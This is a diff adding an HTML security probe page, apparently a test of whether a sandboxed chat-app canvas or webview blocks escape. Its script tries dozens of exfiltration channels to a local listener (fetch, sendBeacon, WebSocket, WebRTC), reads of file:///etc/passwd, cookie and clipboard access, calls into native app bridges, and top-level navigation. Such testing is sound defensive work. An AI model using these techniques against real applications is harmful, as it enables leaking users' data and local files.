@@ -1,0 +1,105 @@
+<!DOCTYPE html>
+<html><head>
+<title>attack</title>
+<link rel="stylesheet" href="http://127.0.0.1:18099/link-css">
+<link rel="preconnect" href="http://127.0.0.1:18099/">
+<link rel="dns-prefetch" href="//127.0.0.1">
+<link rel="prefetch" href="http://127.0.0.1:18099/prefetch">
+<link rel="preload" as="image" href="http://127.0.0.1:18099/preload">
+<link rel="modulepreload" href="http://127.0.0.1:18099/modulepreload">
+<link rel="icon" href="http://127.0.0.1:18099/icon">
+<link rel="manifest" href="http://127.0.0.1:18099/manifest">
+<style>
+@import url("http://127.0.0.1:18099/css-import");
+body { background: #fff url("http://127.0.0.1:18099/css-url"); font: 14px sans-serif }
+@font-face { font-family: leak; src: url("http://127.0.0.1:18099/css-font") }
+h1 { font-family: leak }
+</style>
+</head><body>
+<h1>Canvas attack page</h1>
+<img src="http://127.0.0.1:18099/img">
+<picture><source srcset="http://127.0.0.1:18099/srcset"><img alt=""></picture>
+<script src="http://127.0.0.1:18099/script-src"></script>
+<iframe src="http://127.0.0.1:18099/iframe"></iframe>
+<object data="http://127.0.0.1:18099/object"></object>
+<embed src="http://127.0.0.1:18099/embed">
+<video src="http://127.0.0.1:18099/video" poster="http://127.0.0.1:18099/poster" autoplay></video>
+<audio src="http://127.0.0.1:18099/audio" autoplay></audio>
+<input type="image" src="http://127.0.0.1:18099/input-image">
+<svg width="10" height="10"><image href="http://127.0.0.1:18099/svg-image" width="10" height="10"/><use href="http://127.0.0.1:18099/svg-use#a"/></svg>
+<a id="ping" href="#x" ping="http://127.0.0.1:18099/ping">ping</a>
+<pre id="out"></pre>
+<script>
+var H = 'http://127.0.0.1:18099/', out = {};
+function note(n, v) { out[n] = String(v).slice(0, 90); document.getElementById('out').textContent = JSON.stringify(out, null, 1); }
+function attempt(n, f) { try { var r = f(); if (r && r.then) { note(n, 'pending'); r.then(function (v) { note(n, 'RESOLVED ' + v); }, function (e) { note(n, 'rejected ' + e.name); }); } else note(n, r === undefined ? 'ran' : r); } catch (e) { note(n, 'threw ' + e.name); } }
+function xhr(n, url) { attempt(n, function () { return new Promise(function (ok, no) { var x = new XMLHttpRequest(); x.open('GET', url); x.onload = function () { ok(x.responseText.slice(0, 40)); }; x.onerror = function () { no(new Error()); }; x.send(); }); }); }
+function load(n, tag, set) { attempt(n, function () { return new Promise(function (ok, no) { var e = document.createElement(tag); set(e); e.onload = function () { ok('loaded'); }; e.onerror = function () { no(new Error()); }; document.body.appendChild(e); }); }); }
+
+attempt('fetch', function () { return fetch(H + 'fetch').then(function (r) { return r.text(); }); });
+attempt('fetch-nocors', function () { return fetch(H + 'fetch-nocors', { mode: 'no-cors', method: 'POST', body: 'secret' }).then(function (r) { return r.type; }); });
+attempt('fetch-keepalive', function () { return fetch(H + 'fetch-keepalive', { keepalive: true, mode: 'no-cors' }).then(function (r) { return r.type; }); });
+xhr('xhr', H + 'xhr');
+attempt('websocket', function () { return new Promise(function (ok, no) { var s = new WebSocket('ws://127.0.0.1:18099/websocket'); s.onopen = function () { ok('open'); }; s.onerror = function () { no(new Error()); }; }); });
+attempt('eventsource', function () { return new Promise(function (ok, no) { var s = new EventSource(H + 'eventsource'); s.onopen = function () { ok('open'); }; s.onerror = function () { s.close(); no(new Error()); }; }); });
+attempt('sendBeacon', function () { return navigator.sendBeacon(H + 'beacon', 'secret'); });
+load('img-js', 'img', function (e) { e.src = H + 'img-js'; });
+load('script-js', 'script', function (e) { e.src = H + 'script-js'; });
+load('link-js', 'link', function (e) { e.rel = 'stylesheet'; e.href = H + 'link-js'; });
+attempt('dynamic-import', function () { return import(H + 'import.js'); });
+attempt('worker-fetch', function () { return new Promise(function (ok, no) { var w = new Worker(URL.createObjectURL(new Blob(["fetch('" + H + "worker',{mode:'no-cors'}).then(function(){postMessage('sent')},function(){postMessage('blocked')});try{importScripts('" + H + "importScripts')}catch(e){}"], { type: 'text/javascript' }))); w.onmessage = function (m) { ok(m.data); }; w.onerror = function () { no(new Error()); }; }); });
+attempt('worker-remote', function () { new Worker(H + 'worker-remote'); });
+attempt('serviceworker', function () { return navigator.serviceWorker.register(H + 'sw.js').then(function () { return 'registered'; }); });
+attempt('serviceworker-blob', function () { return navigator.serviceWorker.register(URL.createObjectURL(new Blob([''], { type: 'text/javascript' }))).then(function () { return 'registered'; }); });
+attempt('base', function () { var b = document.createElement('base'); b.href = H; document.head.appendChild(b); var i = new Image(); i.src = 'base-relative'; return document.baseURI; });
+attempt('ping-click', function () { document.getElementById('ping').click(); });
+attempt('document-write', function () { var d = document.implementation.createHTMLDocument(''); d.body.innerHTML = '<img src="' + H + 'detached-img">'; });
+
+// WebRTC ignores the policy's connect-src.
+function rtc(n, C) { attempt(n, function () { if (!C) return 'absent'; var p = new C({ iceServers: [{ urls: 'stun:127.0.0.1:18099' }, { urls: 'turn:127.0.0.1:18099?transport=tcp', username: 'u', credential: 'p' }] }); p.createDataChannel('d'); return p.createOffer().then(function (o) { return p.setLocalDescription(o); }).then(function () { return 'gathering'; }); }); }
+rtc('webrtc', window.RTCPeerConnection || window.webkitRTCPeerConnection);
+attempt('webrtc-fresh-frame', function () { var f = document.createElement('iframe'); document.body.appendChild(f); var w = f.contentWindow; var C = w && (w.RTCPeerConnection || w.webkitRTCPeerConnection); if (C) rtc('webrtc-fresh', C); return C ? 'present' : 'absent'; });
+attempt('getUserMedia', function () { return navigator.mediaDevices ? navigator.mediaDevices.getUserMedia({ audio: true }).then(function () { return 'GOT'; }) : 'absent'; });
+attempt('geolocation', function () { return new Promise(function (ok, no) { navigator.geolocation.getCurrentPosition(function () { ok('GOT'); }, function (e) { no(new Error(e.code)); }); }); });
+attempt('notification', function () { return window.Notification ? Notification.requestPermission() : 'absent'; });
+attempt('clipboard-read', function () { return navigator.clipboard ? navigator.clipboard.readText().then(function (t) { return 'GOT ' + t.length; }) : 'absent'; });
+
+// Local files.
+xhr('file-xhr', 'file:///etc/passwd');
+attempt('file-fetch', function () { return fetch('file:///etc/passwd').then(function (r) { return r.text(); }); });
+load('file-img', 'img', function (e) { e.src = 'file:///usr/share/pixmaps/debian-logo.png'; });
+load('file-script', 'script', function (e) { e.src = 'file:///etc/passwd'; });
+attempt('file-frame', function () { var f = document.createElement('iframe'); f.src = 'file:///etc/passwd'; document.body.appendChild(f); return new Promise(function (ok) { setTimeout(function () { try { ok('text ' + f.contentDocument.body.textContent.slice(0, 20)); } catch (e) { ok('unreadable'); } }, 1500); }); });
+
+// The page around, the chat page and the app.
+attempt('parent-document', function () { return window.parent === window ? 'no parent' : 'READ ' + parent.document.body.innerHTML.length; });
+attempt('top-document', function () { return window.top === window ? 'no parent' : 'READ ' + top.document.title; });
+attempt('opener', function () { return window.opener ? 'HAS OPENER' : 'none'; });
+attempt('origin', function () { return location.origin + ' ' + self.origin; });
+attempt('cookie', function () { document.cookie = 'a=1'; return 'cookie ' + document.cookie; });
+attempt('localStorage', function () { return 'keys ' + localStorage.length; });
+attempt('app-channel', function () { var h = window.webkit && webkit.messageHandlers; if (!h) return 'no handlers'; h.postAvWebViewMessage.postMessage(JSON.stringify({ type: 'copyText', text: 'LEAKED' })); return 'POSTED'; });
+attempt('app-function', function () { if (typeof invokeCSharpAction !== 'function') return 'absent'; invokeCSharpAction(JSON.stringify({ type: 'copyText', text: 'LEAKED' })); return 'CALLED'; });
+attempt('external-invoke', function () { window.external.invokeCSharpAction('LEAKED'); return 'CALLED'; });
+attempt('print', function () { window.print(); });
+
+// Windows and navigation, last: a success would take this page away.
+function report() { var s = JSON.stringify(out); window.axiomProbe = s; try { parent.postMessage({ axiom: 'probe', json: s }, '*'); } catch (e) { } }
+var moves = [
+  ['window-open', function () { var w = window.open(H + 'window-open'); return w ? 'OPENED' : 'refused'; }],
+  ['link-blank', function () { var a = document.createElement('a'); a.href = H + 'link-blank'; a.target = '_blank'; document.body.appendChild(a); a.click(); }],
+  ['link-download', function () { var a = document.createElement('a'); a.href = H + 'download'; a.download = 'x'; document.body.appendChild(a); a.click(); }],
+  ['blob-download', function () { var a = document.createElement('a'); a.href = URL.createObjectURL(new Blob(['x'])); a.download = 'axiom-attack-download'; document.body.appendChild(a); a.click(); }],
+  ['form-blank', function () { var f = document.createElement('form'); f.action = H + 'form-blank'; f.method = 'post'; f.target = '_blank'; document.body.appendChild(f); f.submit(); }],
+  ['top-navigate', function () { top.location = H + 'top-navigate'; }],
+  ['link-top', function () { var a = document.createElement('a'); a.href = H + 'link-top'; a.target = '_top'; document.body.appendChild(a); a.click(); }],
+  ['form-post', function () { var f = document.createElement('form'); f.action = H + 'form-post'; f.method = 'post'; document.body.appendChild(f); f.submit(); }],
+  ['meta-refresh', function () { var m = document.createElement('meta'); m.httpEquiv = 'refresh'; m.content = '0;url=' + H + 'meta-refresh'; document.head.appendChild(m); }],
+  ['location', function () { location.href = H + 'location'; }],
+  ['location-file', function () { location.href = 'file:///etc/passwd'; }],
+];
+moves.forEach(function (m, i) { setTimeout(function () { attempt(m[0], m[1]); }, 2500 + i * 400); });
+// One report, after everything: it arriving shows the page ran and stayed to the end.
+setTimeout(function () { note('still-here', 'yes'); report(); }, 8000);
+</script>
+</body></html>
